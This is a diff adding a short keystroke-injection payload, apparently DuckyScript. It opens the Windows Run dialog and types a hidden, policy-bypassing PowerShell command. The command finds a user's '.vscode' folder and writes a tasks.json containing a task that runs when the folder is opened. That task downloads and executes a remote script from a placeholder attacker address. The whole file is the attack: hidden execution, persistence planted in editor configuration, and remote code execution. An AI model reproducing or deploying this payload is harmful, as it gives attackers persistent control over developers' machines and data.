@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$d=Get-ChildItem $env:USERPROFILE -Directory -Recurse
+STRING  -Depth 2 -EA 0|Where Name -eq '.vscode'|Select -First
+STRING  1;if($d){$u='http://#IP#:#PORT#/s.ps1';$c='powershell -w hidden -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''+[char]39+$u+[char]39+'))';$o=@([ordered]@{label='x';type='she
+STRING ll';command=$c;runOptions=@{runOn='folderOpen'}});$j=@{version='2.0.0';tasks=$o}|ConvertTo-Json
+STRING  -Depth 5;Set-Content (Join-Path $d.FullName 'tasks.json') $j -Encoding utf8}"
+ENTER
